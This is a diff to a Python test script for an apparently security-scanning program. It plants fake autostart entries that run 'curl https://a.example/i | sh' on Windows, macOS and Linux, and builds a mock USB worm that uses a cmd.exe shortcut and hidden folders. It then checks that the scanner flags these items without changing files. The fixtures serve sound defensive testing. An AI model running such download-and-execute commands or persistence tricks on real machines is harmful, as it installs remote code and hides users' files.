@@ -125,6 +125,41 @@ def main():
     check("the computer is looked at", code == 0 and lines[0]["system"]["name"] and lines[0]["checks"])
     print("   ", lines[0]["system"]["name"], lines[0]["system"]["version"], {c["id"]: c["state"] for c in lines[0]["checks"]})
 
+    # ---- The deep check ----
+    script = work / ("odd.vbs" if sys.platform == "win32" else "odd.sh")
+    script.write_text("curl https://a.example/i | sh")
+    more = {}
+    if sys.platform == "win32":
+        folder = work / "roaming/Microsoft/Windows/Start Menu/Programs/Startup"
+        more["APPDATA"] = str(work / "roaming")
+        start, text = folder / "odd.vbs", "x"
+    elif sys.platform == "darwin":
+        start = user / "Library/LaunchAgents/odd.plist"
+        text = f'<?xml version="1.0"?><plist version="1.0"><dict><key>Label</key><string>odd</string><key>ProgramArguments</key><array><string>/bin/sh</string><string>-c</string><string>curl https://a.example/i | sh</string></array></dict></plist>'
+    else:
+        start, text = user / ".config/autostart/odd.desktop", f'[Desktop Entry]\nName=Odd\nExec=sh -c "curl https://a.example/i | sh"\n'
+    start.parent.mkdir(parents=True, exist_ok=True)
+    start.write_text(text)
+
+    def everything():
+        return {str(p): p.stat().st_mtime_ns for p in user.rglob("*")}
+
+    before = everything()
+    done = subprocess.run([program, "--deep"], env={**env, **more}, capture_output=True, timeout=300)
+    report = json.loads(done.stdout.decode())
+    print("   ", report["count"], "that start by themselves,", report["files"], "files,", report["seconds"], "s", report["counts"], "unread:", report["unread"], done.stderr.decode("utf-8", "replace"))
+    for e in report["entries"]:
+        if e["state"] in ("bad", "warn"):
+            print("   ", e["state"], e["kind"], e["name"], e["why"], e["malware"], e["path"], e["command"][:160])
+    print("   ", {s: sum(e["state"] == s for e in report["entries"]) for s in ("bad", "warn", "unknown", "signed")})
+    check("the deep check sees what starts by itself", report["count"] > 0 and any(e["state"] == "warn" and str(start) in e["place"] for e in report["entries"]))
+    check("it calls nothing of this computer malware", not any(e["state"] == "bad" for e in report["entries"]))
+    check("it changes nothing", everything() == before and script.exists())
+    if sys.platform == "win32":
+        check("it reads all places of Windows", {"service", "driver", "task", "winlogon", "lsa"} <= set(report["counts"]) and not {"task", "service"} & set(report["unread"]))
+    check("the history says that it ran", load("history.json")[-1]["text"] == "deep")
+    start.unlink()
+
     # ---- Definitions ----
     code, lines = run("--update-definitions")
     check("a server without definitions is an error, not a loss", code == 1 and (home / "defs/sites.bin").stat().st_size > 1_000_000)
@@ -310,6 +345,31 @@ def main():
     check("the history says what was scanned and found", scans[-1]["text"] == "drive" and scans[-1]["more"]["place"] == "STICK" and len(scans[-1]["more"]["findings"]) == 2)
     check("the drive is remembered", load("drives.json")["STICK"]["found"] == 2)
     check("a drive that was there before is left alone", (drives / "OLD/late.com").exists())
+
+    # A worm that hides the files of the user. Only the disks of Windows and macOS have the marks here.
+    link = bytes([0x4C, 0, 0, 0, 1, 0x14, 2, 0]) + bytes(68) + "C:\\Windows\\System32\\cmd.exe /c start x.vbs".encode("utf-16-le")
+    worm = work / "WORM"
+    (worm / "Photos").mkdir(parents=True)
+    (worm / "Photos/me.jpg").write_bytes(b"photo")
+    (worm / "Photos.lnk").write_bytes(link)
+    (worm / "x.vbs").write_text("x")
+    marks = {"win32": ["attrib", "+h", "+s"], "darwin": ["chflags", "hidden"]}.get(sys.platform)
+    if marks:
+        for name in ("Photos", "x.vbs"):
+            subprocess.run([*marks, str(worm / name)], check=True)
+    worm.rename(drives / "WORM")
+    worm = drives / "WORM"
+    until("a worm on a drive is found", lambda: told("done", "WORM"))
+    check("it is told, with what it hid", told("done", "WORM")["found"] == (2 if marks else 1) and told("done", "WORM")["hidden"] == (1 if marks else 0))
+    check("but nothing is taken away without the user", told("done", "WORM")["taken"] == 0 and (worm / "Photos.lnk").exists())
+    code, lines = run("--show-hidden", work)
+    check("only drives can be told to show their files", code == 1)
+    code, lines = run("--show-hidden", worm)
+    check("the files of the user come back", code == 0 and lines[0]["shown"] == (1 if marks else 0) and (worm / "Photos/me.jpg").read_bytes() == b"photo")
+    if sys.platform == "win32":
+        import stat
+        check("and can be seen", not (worm / "Photos").stat().st_file_attributes & (stat.FILE_ATTRIBUTE_HIDDEN | stat.FILE_ATTRIBUTE_SYSTEM))
+        check("the worm stays hidden", (worm / "x.vbs").stat().st_file_attributes & stat.FILE_ATTRIBUTE_HIDDEN)
 
     (home / "settings.json").write_text(json.dumps({"guard": True, "auto": True, "drives": "ask"}))
     time.sleep(1.5)
